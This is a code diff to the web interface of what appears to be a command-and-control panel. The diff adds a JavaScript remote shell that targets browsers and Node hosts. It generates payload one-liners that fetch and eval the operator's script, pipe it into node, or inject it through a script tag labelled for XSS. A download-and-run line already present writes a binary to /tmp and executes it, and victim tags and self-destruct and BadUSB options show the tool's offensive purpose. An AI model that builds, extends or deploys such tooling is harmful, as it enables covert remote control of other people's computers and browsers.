@@ -9,6 +9,7 @@ import "./theme.css";
 const FEATURE_FILE_TRANSFER = 1;
 const FEATURE_PROXY = 2;
 const FEATURE_FILE_MANAGER = 4;
+const FEATURE_JS_SHELL = 8;
 
 function hostHasFeature(host, bit) {
   return Boolean((host.features || 0) & bit);
@@ -57,8 +58,12 @@ const app = state({
   sidebarOpen: false, // mobile hamburger state
   buildTargets: [],
   buildTarget: "linux-amd64",
+  buildKind: "go", // "go" | "js"
   buildServer: "",
   buildTags: "",
+  jsUsername: "",
+  jsReconnect: true,
+  jsCopied: "",
   building: false,
   hostDetailsId: null, // which host is shown in the details overlay
   search: "", // sidebar filter text
@@ -234,6 +239,10 @@ function closePalette() {
 }
 
 function openModal(name) {
+  if (name === "js") {
+    app.buildKind = "js";
+    name = "build";
+  }
   app.modal = name;
 }
 
@@ -344,6 +353,192 @@ const termCtl = (() => {
   let term = null;
   let fit = null;
   let ws = null;
+  let isJs = false;
+  let jsIncomplete = false;
+  let jsLine = "";
+  let jsPos = 0;
+  const jsHistory = [];
+  let jsHistIdx = -1;
+
+  const redrawJsLine = (oldLen, oldPos) => {
+    if (!term) return;
+    const back = oldLen - oldPos;
+    if (back > 0) term.write(`\x1b[${back}D`);
+    term.write("\x1b[K" + jsLine);
+    const fwd = jsLine.length - jsPos;
+    if (fwd > 0) term.write(`\x1b[${fwd}D`);
+  };
+
+  const replaceJsLine = (next) => {
+    const oldLen = jsLine.length;
+    const oldPos = jsPos;
+    jsLine = next;
+    jsPos = jsLine.length;
+    redrawJsLine(oldLen, oldPos);
+  };
+
+  const handleJsInput = (d) => {
+    if (!ws || ws.readyState !== WebSocket.OPEN) return;
+    for (let i = 0; i < d.length; i++) {
+      const ch = d[i];
+      const code = d.charCodeAt(i);
+      if (ch === "\r" || ch === "\n") {
+        if (ch === "\n" && i > 0 && d[i - 1] === "\r") continue;
+        const submitted = jsLine;
+        term.write("\r\n");
+        jsLine = "";
+        jsPos = 0;
+        if (submitted.trim() === "/reset") {
+          ws.send(JSON.stringify({ type: "js_eval", code: "", reset: true }));
+        } else {
+          if (submitted && jsHistory[jsHistory.length - 1] !== submitted) {
+            jsHistory.push(submitted);
+            if (jsHistory.length > 200) jsHistory.shift();
+          }
+          ws.send(JSON.stringify({ type: "js_eval", code: submitted }));
+        }
+        jsHistIdx = -1;
+      } else if (ch === "\x04") {
+        if (!jsLine) {
+          const c = current();
+          if (c) killSession(c.id);
+        } else if (jsPos < jsLine.length) {
+          const oldLen = jsLine.length;
+          jsLine = jsLine.slice(0, jsPos) + jsLine.slice(jsPos + 1);
+          redrawJsLine(oldLen, jsPos);
+        }
+      } else if (ch === "\x03") {
+        term.write("^C\r\n");
+        const wasIncomplete = jsIncomplete;
+        jsLine = "";
+        jsPos = 0;
+        jsHistIdx = -1;
+        if (wasIncomplete) {
+          ws.send(JSON.stringify({ type: "js_eval", code: "", reset: true }));
+        } else {
+          term.write("\x1b[32mjs>\x1b[0m ");
+        }
+      } else if (ch === "\x7f" || ch === "\x08") {
+        if (jsPos > 0) {
+          const oldLen = jsLine.length;
+          jsLine = jsLine.slice(0, jsPos - 1) + jsLine.slice(jsPos);
+          jsPos--;
+          redrawJsLine(oldLen, jsPos);
+        }
+      } else if (ch === "\x01") {
+        if (jsPos > 0) term.write(`\x1b[${jsPos}D`);
+        jsPos = 0;
+      } else if (ch === "\x05") {
+        if (jsLine.length > jsPos) term.write(`\x1b[${jsLine.length - jsPos}C`);
+        jsPos = jsLine.length;
+      } else if (ch === "\x15") {
+        const oldLen = jsLine.length;
+        const oldPos = jsPos;
+        jsLine = jsLine.slice(jsPos);
+        redrawJsLine(oldLen, oldPos);
+        jsPos = 0;
+        if (jsLine.length) term.write(`\x1b[${jsLine.length}D`);
+      } else if (ch === "\x0b") {
+        const oldLen = jsLine.length;
+        jsLine = jsLine.slice(0, jsPos);
+        redrawJsLine(oldLen, jsPos);
+      } else if (ch === "\x17") {
+        const before = jsLine.slice(0, jsPos);
+        const trimmed = before.replace(/\S+\s*$/, "");
+        const oldLen = jsLine.length;
+        jsLine = trimmed + jsLine.slice(jsPos);
+        jsPos = trimmed.length;
+        redrawJsLine(oldLen, jsPos);
+      } else if (ch === "\x0c") {
+        term.write("\x1b[2J\x1b[H");
+        term.write(jsIncomplete ? "\x1b[33m... \x1b[0m" : "\x1b[32mjs>\x1b[0m ");
+        term.write(jsLine);
+        if (jsLine.length > jsPos) term.write(`\x1b[${jsLine.length - jsPos}D`);
+      } else if (code === 0x1b) {
+        const rest = d.slice(i);
+        if (rest.startsWith("\x1b[200~")) {
+          const end = d.indexOf("\x1b[201~", i + 6);
+          if (end !== -1) {
+            const pasted = d.slice(i + 6, end);
+            i = end + 5;
+            handleJsInput(pasted);
+            continue;
+          }
+        }
+        let seq = null;
+        let consumed = 1;
+        if (rest.startsWith("\x1b[3~")) {
+          seq = "delete";
+          consumed = 4;
+        } else if (rest.startsWith("\x1b[D") || rest.startsWith("\x1bOD")) {
+          seq = "left";
+          consumed = 3;
+        } else if (rest.startsWith("\x1b[C") || rest.startsWith("\x1bOC")) {
+          seq = "right";
+          consumed = 3;
+        } else if (rest.startsWith("\x1b[A") || rest.startsWith("\x1bOA")) {
+          seq = "up";
+          consumed = 3;
+        } else if (rest.startsWith("\x1b[B") || rest.startsWith("\x1bOB")) {
+          seq = "down";
+          consumed = 3;
+        } else if (rest.startsWith("\x1b[H") || rest.startsWith("\x1bOH") || rest.startsWith("\x1b[1~")) {
+          seq = "home";
+          consumed = rest.startsWith("\x1b[1~") ? 4 : 3;
+        } else if (rest.startsWith("\x1b[F") || rest.startsWith("\x1bOF") || rest.startsWith("\x1b[4~")) {
+          seq = "end";
+          consumed = rest.startsWith("\x1b[4~") ? 4 : 3;
+        }
+        if (seq === "left") {
+          if (jsPos > 0) {
+            jsPos--;
+            term.write("\x1b[D");
+          }
+        } else if (seq === "right") {
+          if (jsPos < jsLine.length) {
+            jsPos++;
+            term.write("\x1b[C");
+          }
+        } else if (seq === "home") {
+          if (jsPos > 0) term.write(`\x1b[${jsPos}D`);
+          jsPos = 0;
+        } else if (seq === "end") {
+          if (jsLine.length > jsPos) term.write(`\x1b[${jsLine.length - jsPos}C`);
+          jsPos = jsLine.length;
+        } else if (seq === "delete") {
+          if (jsPos < jsLine.length) {
+            const oldLen = jsLine.length;
+            jsLine = jsLine.slice(0, jsPos) + jsLine.slice(jsPos + 1);
+            redrawJsLine(oldLen, jsPos);
+          }
+        } else if (seq === "up") {
+          if (jsHistory.length) {
+            if (jsHistIdx === -1) jsHistIdx = jsHistory.length;
+            if (jsHistIdx > 0) {
+              jsHistIdx--;
+              replaceJsLine(jsHistory[jsHistIdx]);
+            }
+          }
+        } else if (seq === "down") {
+          if (jsHistIdx !== -1) {
+            jsHistIdx++;
+            if (jsHistIdx >= jsHistory.length) {
+              jsHistIdx = -1;
+              replaceJsLine("");
+            } else {
+              replaceJsLine(jsHistory[jsHistIdx]);
+            }
+          }
+        }
+        i += consumed - 1;
+      } else if (code >= 0x20 || ch === "\t") {
+        const oldLen = jsLine.length;
+        jsLine = jsLine.slice(0, jsPos) + ch + jsLine.slice(jsPos);
+        jsPos++;
+        redrawJsLine(oldLen, jsPos);
+      }
+    }
+  };
 
   const doFit = () => {
     if (fit) {
@@ -372,6 +567,11 @@ const termCtl = (() => {
       }
       ws = null;
     }
+    isJs = false;
+    jsIncomplete = false;
+    jsLine = "";
+    jsPos = 0;
+    jsHistIdx = -1;
     if (term) {
       term.dispose();
       term = null;
@@ -385,6 +585,11 @@ const termCtl = (() => {
     const termHost = document.getElementById("term-host");
     if (!termHost) return;
     termHost.innerHTML = "";
+    isJs = app.sessions.find((s) => s.id === id)?.kind === "js";
+    jsIncomplete = false;
+    jsLine = "";
+    jsPos = 0;
+    jsHistIdx = -1;
 
     term = new Terminal({
       theme: draculaTheme,
@@ -418,6 +623,8 @@ const termCtl = (() => {
         try {
           const msg = JSON.parse(ev.data);
           if (msg.type === "exit") app.connected = false;
+          else if (msg.type === "meta") isJs = msg.session?.kind === "js";
+          else if (msg.type === "js_status") jsIncomplete = Boolean(msg.incomplete);
         } catch {
           /* ignore */
         }
@@ -429,7 +636,8 @@ const termCtl = (() => {
     const enc = new TextEncoder();
     term.onData((d) => {
       if (ws && ws.readyState === WebSocket.OPEN) {
-        ws.send(enc.encode(d));
+        if (isJs) handleJsInput(d);
+        else ws.send(enc.encode(d));
       }
     });
     // Mouse events are handled by xterm internally when mouseEvents:true and
@@ -797,6 +1005,15 @@ async function openHostShell(hostId) {
   await apiPost(`/api/hosts/${hostId}/shells`, { cols, rows });
 }
 
+async function openHostJsShell(hostId) {
+  const host = app.hosts.find((h) => h.id === hostId);
+  if (!host || !host.alive) return;
+  app.lastUserActionAt = Date.now();
+  const cols = termCtl.term?.cols || 80;
+  const rows = termCtl.term?.rows || 24;
+  await apiPost(`/api/hosts/${hostId}/shells`, { cols, rows, command: "js" });
+}
+
 async function selfDestructHost(hostId) {
   const host = app.hosts.find((h) => h.id === hostId);
   if (!host || !host.alive) return;
@@ -864,6 +1081,61 @@ function buildClientUrl() {
   const q = { target: t, server: s };
   if (tg) q.tags = tg;
   return `/api/build/client?${new URLSearchParams(q)}`;
+}
+
+function defaultMuxUrl() {
+  const proto = location.protocol === "https:" ? "wss" : "ws";
+  return `${proto}://${location.host}/mux`;
+}
+
+function jsBuilderParams() {
+  const q = { server: app.buildServer || defaultMuxUrl() };
+  if (app.buildTags) q.tags = app.buildTags;
+  if (app.jsUsername) q.username = app.jsUsername;
+  if (!app.jsReconnect) q.reconnect = "0";
+  return new URLSearchParams(q);
+}
+
+function buildJsUrl() {
+  return `/api/build/jsh?${jsBuilderParams()}`;
+}
+
+function jsBuilderSnippets() {
+  const params = jsBuilderParams();
+  params.set("token", app.buildToken || "YOUR_BUILD_TOKEN");
+  const url = `${location.protocol}//${location.host}/dl/jsh?${params}`;
+  return {
+    browser: `<script src="${url}"></script>`,
+    devtools: `fetch('${url}').then(r => r.text()).then(eval)`,
+    nodeUnix: `curl -sL '${url}' | node`,
+    nodeWin: `node -e "fetch('${url}').then(r => r.text()).then(eval)"`,
+  };
+}
+
+async function downloadJsPayload() {
+  if (app.building) return;
+  app.building = true;
+  try {
+    const res = await fetch(buildJsUrl());
+    if (!res.ok) {
+      const err = await res.json().catch(() => ({}));
+      alert("Build failed: " + (err.detail || res.statusText));
+      return;
+    }
+    const blob = await res.blob();
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement("a");
+    a.href = url;
+    a.download = "rsl-jsh.js";
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    URL.revokeObjectURL(url);
+  } catch (err) {
+    alert("Build failed: " + err.message);
+  } finally {
+    app.building = false;
+  }
 }
 
 async function downloadClient() {
@@ -1139,7 +1411,9 @@ const sessionRow = (s) =>
       el("div", { class: "remote" }, s.remote),
       el("div", { class: "sub" }, `#${s.id}`)
     ),
-    el("span", { class: "badge " + s.transport }, s.transport)
+    s.kind === "js"
+      ? el("span", { class: "badge js" }, "js")
+      : el("span", { class: "badge " + s.transport }, s.transport)
   );
 
 const hostRow = (h) =>
@@ -1161,16 +1435,34 @@ const hostRow = (h) =>
       )
     ),
     el(
-      "button",
-      {
-        class: "btn micro",
-        onclick: (e) => {
-          e.stopPropagation();
-          openHostShell(h.id);
-        },
-        title: "Open a new PTY shell on this host",
-      },
-      "+ shell"
+      "div",
+      { class: "host-quick-actions" },
+      h.runtime !== "browser" &&
+        el(
+          "button",
+          {
+            class: "btn micro",
+            onclick: (e) => {
+              e.stopPropagation();
+              openHostShell(h.id);
+            },
+            title: "Open a new PTY shell on this host",
+          },
+          "+ shell"
+        ),
+      hostHasFeature(h, FEATURE_JS_SHELL) &&
+        el(
+          "button",
+          {
+            class: "btn micro js-btn",
+            onclick: (e) => {
+              e.stopPropagation();
+              openHostJsShell(h.id);
+            },
+            title: "Open a JavaScript REPL channel on this host",
+          },
+          "+ js"
+        )
     )
   );
 
@@ -1209,64 +1501,173 @@ const BuildModal = () =>
     () => app.modal === "build",
     () =>
       ModalShell({
-        title: "Build client",
+        title: () => (app.buildKind === "js" ? "Build JavaScript shell" : "Build Go client"),
         onClose: closeModal,
         children: [
           el(
             "label",
             { class: "field" },
-            el("span", {}, "Server URL"),
-            el("input", {
-              type: "text",
-              placeholder: "ws://1.2.3.4:8080/mux",
-              value: () => app.buildServer,
-              oninput: (e) => (app.buildServer = e.target.value),
-            })
-          ),
-          el(
-            "label",
-            { class: "field" },
-            el("span", {}, "Tags"),
-            el("input", {
-              type: "text",
-              placeholder: "victim-1",
-              value: () => app.buildTags,
-              oninput: (e) => (app.buildTags = e.target.value),
-            })
-          ),
-          el(
-            "label",
-            { class: "field" },
-            el("span", {}, "Target"),
+            el("span", {}, "Client type"),
             el(
               "select",
-              {
-                onchange: (e) => (app.buildTarget = e.target.value),
-              },
-              list(
-                () => app.buildTargets,
-                (t) => t,
-                (t) =>
-                  el(
-                    "option",
-                    { value: t, selected: () => app.buildTarget === t },
-                    t
-                  )
-              )
+              { onchange: (e) => (app.buildKind = e.target.value) },
+              el("option", { value: "go", selected: () => app.buildKind === "go" }, "Go binary (native PTY, files, proxy)"),
+              el("option", { value: "js", selected: () => app.buildKind === "js" }, "JavaScript shell (browser & Node 22+)")
             )
           ),
-          el(
-            "button",
-            {
-              class: "btn",
-              disabled: () => app.building,
-              onclick: downloadClient,
-            },
-            () => (app.building ? "Building…" : "Download")
+          when(
+            () => app.buildKind === "go",
+            () => [
+              el(
+                "label",
+                { class: "field" },
+                el("span", {}, "Server URL"),
+                el("input", {
+                  type: "text",
+                  placeholder: "ws://1.2.3.4:8080/mux",
+                  value: () => app.buildServer,
+                  oninput: (e) => (app.buildServer = e.target.value),
+                })
+              ),
+              el(
+                "label",
+                { class: "field" },
+                el("span", {}, "Tags"),
+                el("input", {
+                  type: "text",
+                  placeholder: "victim-1",
+                  value: () => app.buildTags,
+                  oninput: (e) => (app.buildTags = e.target.value),
+                })
+              ),
+              el(
+                "label",
+                { class: "field" },
+                el("span", {}, "Target"),
+                el(
+                  "select",
+                  { onchange: (e) => (app.buildTarget = e.target.value) },
+                  list(
+                    () => app.buildTargets,
+                    (t) => t,
+                    (t) => el("option", { value: t, selected: () => app.buildTarget === t }, t)
+                  )
+                )
+              ),
+              el(
+                "button",
+                { class: "btn", disabled: () => app.building, onclick: downloadClient },
+                () => (app.building ? "Building…" : "Download binary")
+              ),
+            ]
+          ),
+          when(
+            () => app.buildKind === "js",
+            () => JsBuilderPanel()
           ),
         ],
       })
   );
+
+const JsBuilderPanel = () => {
+  const copyBtn = (key, fn) =>
+    el(
+      "button",
+      {
+        class: "btn micro",
+        onclick: () =>
+          copyText(fn(), () => {
+            app.jsCopied = key;
+            setTimeout(() => {
+              if (app.jsCopied === key) app.jsCopied = "";
+            }, 1200);
+          }),
+      },
+      () => (app.jsCopied === key ? "Copied!" : "Copy")
+    );
+  const snippetBlock = (key, label, fn) =>
+    el(
+      "div",
+      { class: "payload-block" },
+      el("div", { class: "list-group-label" }, el("span", {}, label)),
+      el("pre", { class: "payload-script" }, fn),
+      copyBtn(key, fn)
+    );
+  return el(
+    "div",
+    { class: "js-builder" },
+    el(
+      "label",
+      { class: "field" },
+      el("span", {}, "Server URL"),
+      el("input", {
+        type: "text",
+        placeholder: defaultMuxUrl(),
+        value: () => app.buildServer,
+        oninput: (e) => (app.buildServer = e.target.value),
+      })
+    ),
+    el(
+      "div",
+      { class: "field-row" },
+      el(
+        "label",
+        { class: "field" },
+        el("span", {}, "Tags"),
+        el("input", {
+          type: "text",
+          placeholder: "browser-1",
+          value: () => app.buildTags,
+          oninput: (e) => (app.buildTags = e.target.value),
+        })
+      ),
+      el(
+        "label",
+        { class: "field" },
+        el("span", {}, "Username override (optional)"),
+        el("input", {
+          type: "text",
+          placeholder: "(default)",
+          value: () => app.jsUsername,
+          oninput: (e) => (app.jsUsername = e.target.value),
+        })
+      )
+    ),
+    el(
+      "label",
+      { class: "field inline" },
+      el("input", {
+        type: "checkbox",
+        checked: () => app.jsReconnect,
+        onchange: (e) => (app.jsReconnect = e.target.checked),
+      }),
+      el("span", {}, "Auto-reconnect on disconnect")
+    ),
+    el(
+      "button",
+      { class: "btn", disabled: () => app.building, onclick: downloadJsPayload },
+      () => (app.building ? "Building…" : "Download rsl-jsh.js (minified)")
+    ),
+    snippetBlock("browser", "Browser — <script> tag (HTML / XSS)", () => jsBuilderSnippets().browser),
+    snippetBlock("devtools", "Browser — DevTools console", () => jsBuilderSnippets().devtools),
+    snippetBlock("node-unix", "Node 22+ — Linux / macOS", () => jsBuilderSnippets().nodeUnix),
+    snippetBlock("node-win", "Node 22+ — Windows (cmd / PowerShell)", () => jsBuilderSnippets().nodeWin),
+    el(
+      "div",
+      { class: "js-manual" },
+      el("div", { class: "list-group-label" }, el("span", {}, "Usage manual")),
+      el(
+        "ul",
+        {},
+        el("li", {}, "No dependencies or native binary required: payload uses built-in WebSocket + JS eval and connects to /mux."),
+        el("li", {}, "Browser tabs appear as runtime=browser hosts with a single persistent js channel in the page's global context (document, window, fetch)."),
+        el("li", {}, "Node hosts get a persistent VM-backed js REPL (+ js) and regular OS shell channels (+ shell: bash, cmd, powershell, sh)."),
+        el("li", {}, "At the js> prompt: top-level await and multi-line blocks work; /reset clears the VM context or pending input; Ctrl+D on an empty line closes the channel."),
+        el("li", {}, "BUILD_TOKEN is embedded automatically when set; raw script is available at /dl/jsh?token=...&raw=1.")
+      )
+    )
+  );
+};
 
 const BadUsbModal = () =>
   when(
@@ -1436,6 +1837,14 @@ const PayloadsModal = () =>
         }
         return `curl -sL '${httpProto}://${host}/dl?token=${token}&os=${app.payloadOs}&arch=${app.payloadArch}' -o /tmp/rsl\nchmod +x /tmp/rsl\n/tmp/rsl &`;
       };
+      const makeJsBrowserPayload = () =>
+        `<script src="${httpProto}://${host}/dl/jsh?token=${token}"></script>\n\n// Or paste in DevTools console:\nfetch('${httpProto}://${host}/dl/jsh?token=${token}').then(r => r.text()).then(eval)`;
+      const makeJsNodePayload = () => {
+        if (app.payloadOs === "windows") {
+          return `node -e "fetch('${httpProto}://${host}/dl/jsh?token=${token}').then(r => r.text()).then(eval)"`;
+        }
+        return `curl -sL '${httpProto}://${host}/dl/jsh?token=${token}' | node`;
+      };
       const copy = (fn) =>
         navigator.clipboard.writeText(typeof fn === "function" ? fn() : fn).catch(() => {});
       const block = (title, fn) =>
@@ -1455,7 +1864,9 @@ const PayloadsModal = () =>
         `# TLS\n${makeTlsPayload()}\n\n` +
         `# HTTP webshell\n${makeWebPayload()}\n\n` +
         `# Mux / Go client\n${makeMuxPayload()}\n\n` +
-        `# Mux / download & run (${app.payloadOs}/${app.payloadArch})\n${makeMuxDownloadPayload()}`;
+        `# Mux / download & run (${app.payloadOs}/${app.payloadArch})\n${makeMuxDownloadPayload()}\n\n` +
+        `# JS shell — browser\n${makeJsBrowserPayload()}\n\n` +
+        `# JS shell — Node 22+\n${makeJsNodePayload()}`;
       const copyAll = async () => {
         try {
           await navigator.clipboard.writeText(allPayloads());
@@ -1511,6 +1922,8 @@ const PayloadsModal = () =>
           block("HTTP webshell", makeWebPayload),
           block("Mux / Go client", makeMuxPayload),
           block(() => `Mux / download & run (${app.payloadOs}/${app.payloadArch})`, makeMuxDownloadPayload),
+          block("JS shell / Browser (console or <script>)", makeJsBrowserPayload),
+          block("JS shell / Node 22+", makeJsNodePayload),
         ],
       });
     }
@@ -1567,6 +1980,7 @@ const HostDetails = () =>
             "div",
             { class: "host-details-meta" },
             kv("Remote", h.remote),
+            kv("Runtime", h.runtime || "go"),
             kv("Tags", h.tags || "—"),
             kv("Status", h.alive ? "alive" : "dead"),
             kv("Channels", `${h.channels || 0}`),
@@ -1602,13 +2016,13 @@ const HostDetails = () =>
                 el(
                   "div",
                   { class: "sub" },
-                  c.alive ? "alive" : "exited"
+                  `${c.kind === "js" ? "JavaScript REPL · " : ""}${c.alive ? "alive" : "exited"}`
                 )
               ),
               el(
                 "span",
-                { class: "badge " + (c.alive ? "mux" : "dead") },
-                c.alive ? "mux" : "dead"
+                { class: "badge " + (c.alive ? (c.kind === "js" ? "js" : "mux") : "dead") },
+                c.alive ? (c.kind === "js" ? "js" : "mux") : "dead"
               )
             )
           ),
@@ -1623,17 +2037,34 @@ const HostDetails = () =>
           el(
             "div",
             { class: "host-details-actions" },
-            el(
-              "button",
-              {
-                class: "btn",
-                disabled: () => !h.alive,
-                onclick: () => {
-                  openHostShell(h.id);
-                  closeHostDetails();
+            h.runtime !== "browser" &&
+              el(
+                "button",
+                {
+                  class: "btn",
+                  disabled: () => !h.alive,
+                  onclick: () => {
+                    openHostShell(h.id);
+                    closeHostDetails();
+                  },
                 },
-              },
-              "+ new shell"
+                "+ new shell"
+              ),
+            when(
+              () => hostHasFeature(h, FEATURE_JS_SHELL),
+              () =>
+                el(
+                  "button",
+                  {
+                    class: "btn js-btn",
+                    disabled: () => !h.alive,
+                    onclick: () => {
+                      openHostJsShell(h.id);
+                      closeHostDetails();
+                    },
+                  },
+                  "+ JS shell"
+                )
             ),
             el(
               "button",
@@ -2018,7 +2449,18 @@ const HelpModal = () =>
             el("div", { class: "shortcut-key" }, "Drag sidebar edge"),
             el("div", { class: "shortcut-desc" }, "Resize sidebar"),
             el("div", { class: "shortcut-key" }, "Drag log panel edge"),
-            el("div", { class: "shortcut-desc" }, "Resize event log")
+            el("div", { class: "shortcut-desc" }, "Resize event log"),
+            el("div", { class: "list-group-label shortcut-section" }, el("span", {}, "JavaScript shell (js>)")),
+            el("div", { class: "shortcut-key" }, "Enter"),
+            el("div", { class: "shortcut-desc" }, "Evaluate code (supports top-level await)"),
+            el("div", { class: "shortcut-key" }, "↑ / ↓"),
+            el("div", { class: "shortcut-desc" }, "Browse input history"),
+            el("div", { class: "shortcut-key" }, "/reset"),
+            el("div", { class: "shortcut-desc" }, "Clear pending multi-line input and reset VM context"),
+            el("div", { class: "shortcut-key" }, "Ctrl + C"),
+            el("div", { class: "shortcut-desc" }, "Cancel current input / multi-line block"),
+            el("div", { class: "shortcut-key" }, "Ctrl + D"),
+            el("div", { class: "shortcut-desc" }, "Delete char, or close channel on empty line")
           ),
         ],
       })
@@ -2146,6 +2588,14 @@ const Sidebar = () =>
       el(
         "button",
         {
+          class: "btn js-btn",
+          onclick: () => openModal("js"),
+        },
+        "Build JS"
+      ),
+      el(
+        "button",
+        {
           class: "btn",
           onclick: () => openModal("badusb"),
         },
@@ -2211,6 +2661,7 @@ const ToolbarActions = ({ isDropdown = false, onAction, className }) => {
         disabled: () =>
           !current() ||
           !current().alive ||
+          current().kind === "js" ||
           current().transport === "webshell" ||
           current().transport === "mux" ||
           current().upgraded,
@@ -2250,6 +2701,10 @@ const Toolbar = () =>
             { class: () => "badge " + (current() ? current().transport : "") },
             () => (current() ? current().transport : "")
           )
+      ),
+      when(
+        () => current() && current().kind === "js",
+        () => el("span", { class: "badge js" }, "JavaScript")
       ),
       when(
         () => current() && current().upgraded && current().transport !== "mux",
